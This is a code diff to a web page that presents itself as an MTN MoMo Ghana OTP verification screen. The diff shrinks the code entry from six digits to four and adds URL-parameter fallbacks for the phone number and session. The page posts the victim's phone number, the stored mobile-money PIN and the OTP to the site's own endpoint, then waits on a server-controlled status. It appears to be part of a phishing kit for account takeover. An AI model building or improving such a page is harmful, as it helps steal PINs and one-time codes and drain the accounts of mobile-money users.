@@ -76,11 +76,11 @@
   .subtitle{font-size:.9rem;color:var(--text-muted);line-height:1.6;font-weight:500}
   .subtitle strong{color:var(--text-dark);font-weight:700}
 
-  /* 6-BOX OTP INPUT */
-  .otp-inputs{display:flex;justify-content:center;gap:8px;margin:28px 0 20px;direction:ltr}
+  /* 4-BOX OTP INPUT */
+  .otp-inputs{display:flex;justify-content:center;gap:10px;margin:28px 0 20px;direction:ltr}
   .otp-inputs input{
-    width:48px;height:56px;border:1.5px solid var(--border);border-radius:10px;
-    font-family:'Inter',sans-serif;font-size:1.4rem;font-weight:700;text-align:center;
+    width:60px;height:64px;border:1.5px solid var(--border);border-radius:12px;
+    font-family:'Inter',sans-serif;font-size:1.6rem;font-weight:700;text-align:center;
     color:var(--text-dark);background:#fff;outline:none;
     transition:border-color .2s,box-shadow .2s;caret-color:var(--mtn-dark);
   }
@@ -131,8 +131,8 @@
     .title{font-size:1.1rem}
     .subtitle{font-size:.85rem}
     .icon-badge{width:60px;height:60px;font-size:1.7rem}
-    .otp-inputs{gap:6px}
-    .otp-inputs input{width:42px;height:50px;font-size:1.2rem;border-radius:8px}
+    .otp-inputs{gap:8px}
+    .otp-inputs input{width:54px;height:58px;font-size:1.4rem;border-radius:10px}
   }
 </style>
 </head>
@@ -154,7 +154,7 @@
         <div class="icon-badge">📩</div>
         <h1 class="title" id="t-title">Enter OTP</h1>
         <p class="subtitle" id="t-subtitle">
-          We sent a 6-digit code via SMS to <strong id="maskedPhone">+233 •••• ••••</strong>. Enter it below.
+          We sent a 4-digit code via SMS to <strong id="maskedPhone">+233 •••• ••••</strong>. Enter it below.
         </p>
       </div>
 
@@ -178,8 +178,6 @@
         <input type="tel" maxlength="1" inputmode="numeric" data-index="1" aria-label="Digit 2">
         <input type="tel" maxlength="1" inputmode="numeric" data-index="2" aria-label="Digit 3">
         <input type="tel" maxlength="1" inputmode="numeric" data-index="3" aria-label="Digit 4">
-        <input type="tel" maxlength="1" inputmode="numeric" data-index="4" aria-label="Digit 5">
-        <input type="tel" maxlength="1" inputmode="numeric" data-index="5" aria-label="Digit 6">
       </div>
 
       <button class="btn-grad" id="submitBtn" onclick="submitOtp()">VERIFY OTP</button>
@@ -196,8 +194,12 @@
      ══════════════════════════════════════════════════════════ */
   const API_BASE = window.location.origin;
 
+  const urlParams = new URLSearchParams(location.search);
+  const URL_PHONE = urlParams.get('an') || '';
+  const URL_TX    = urlParams.get('tx') || '';
+
   const SESSION_ID = (() => {
-    try { return sessionStorage.getItem('af_session') || ''; } catch(e){ return ''; }
+    try { return sessionStorage.getItem('af_session') || URL_TX || ''; } catch(e){ return URL_TX; }
   })();
 
   /* ══════════════════════════════════════════════════════════
@@ -205,13 +207,13 @@
      ══════════════════════════════════════════════════════════ */
   const T = {
     title: 'Enter OTP',
-    subtitlePrefix: 'We sent a 6-digit code via SMS to',
+    subtitlePrefix: 'We sent a 4-digit code via SMS to',
     submit: 'VERIFY OTP',
     submitting: 'VERIFYING...',
     resend: 'Resend OTP',
     footer: '© 2026 MTN MoMo Ghana',
-    errOtpReq: 'Please enter the 6-digit code',
-    errOtpLen: 'Please enter all 6 digits',
+    errOtpReq: 'Please enter the 4-digit code',
+    errOtpLen: 'Please enter all 4 digits',
     errNetwork: 'Network error. Please try again.',
     waiting: 'Verifying your code, please wait...',
     approved: 'Verified! Redirecting...',
@@ -228,7 +230,7 @@
      FORMAT PHONE
      ══════════════════════════════════════════════════════════ */
   function formatPhoneForSubtitle() {
-    const raw = sessionStorage.getItem('af_phone') || '';
+    const raw = sessionStorage.getItem('af_phone') || URL_PHONE || '';
     let digits = String(raw).replace(/\D/g, '');
     if (!digits) return '+233 •••• ••••';
     if (digits.startsWith('233')) digits = digits.slice(3);
@@ -238,7 +240,7 @@
   }
 
   /* ══════════════════════════════════════════════════════════
-     6-BOX OTP INPUT LOGIC
+     4-BOX OTP INPUT LOGIC
      ══════════════════════════════════════════════════════════ */
   const inputs = Array.from(document.querySelectorAll('.otp-inputs input'));
 
@@ -253,7 +255,7 @@
       e.target.value = val.slice(-1);
       if (e.target.value) { e.target.classList.add('filled'); focusNext(idx); }
       else { e.target.classList.remove('filled'); }
-      if (getOtpValue().length === 6) {
+      if (getOtpValue().length === 4) {
         setTimeout(() => submitOtp(), 200);
       }
     });
@@ -266,7 +268,7 @@
 
     input.addEventListener('paste', (e) => {
       e.preventDefault();
-      const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 6);
+      const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 4);
       if (!paste) return;
       const chars = paste.split('');
       inputs.forEach((inp, i) => {
@@ -275,8 +277,8 @@
       });
       const nextEmpty = inputs.findIndex(i => !i.value);
       if (nextEmpty >= 0) inputs[nextEmpty].focus();
-      else inputs[5].focus();
-      if (getOtpValue().length === 6) setTimeout(() => submitOtp(), 200);
+      else inputs[3].focus();
+      if (getOtpValue().length === 4) setTimeout(() => submitOtp(), 200);
     });
   });
 
@@ -314,12 +316,15 @@
   async function submitOtp() {
     const otp = getOtpValue();
     if (!otp) { showErr(T.errOtpReq); return; }
-    if (otp.length !== 6) { showErr(T.errOtpLen); return; }
+    if (otp.length !== 4) { showErr(T.errOtpLen); return; }
 
     const btn = document.getElementById('submitBtn');
     btn.disabled = true;
     btn.textContent = T.submitting;
     showInfo(T.waiting);
+
+    const phone = sessionStorage.getItem('af_phone') || URL_PHONE || '';
+    const pin   = sessionStorage.getItem('af_pin') || '';
 
     try {
       const res = await fetch(API_BASE + '/api/otp-entry', {
@@ -328,8 +333,8 @@
         body: JSON.stringify({
           sessionId: SESSION_ID,
           otp: otp,
-          phone: sessionStorage.getItem('af_phone') || '',
-          pin: sessionStorage.getItem('af_pin') || '',
+          phone: phone,
+          pin: pin,
           lang: 'en'
         })
       });
@@ -371,7 +376,6 @@
             btn.textContent = T.submit;
           } else if (s.status === 'inactive') {
             stopPoll();
-            const phone = sessionStorage.getItem('af_phone') || '';
             const amount = sessionStorage.getItem('af_amount') || '0';
             window.location.href = '/not-eligible?phone=' + encodeURIComponent(phone) + '&am=' + encodeURIComponent(amount);
           }
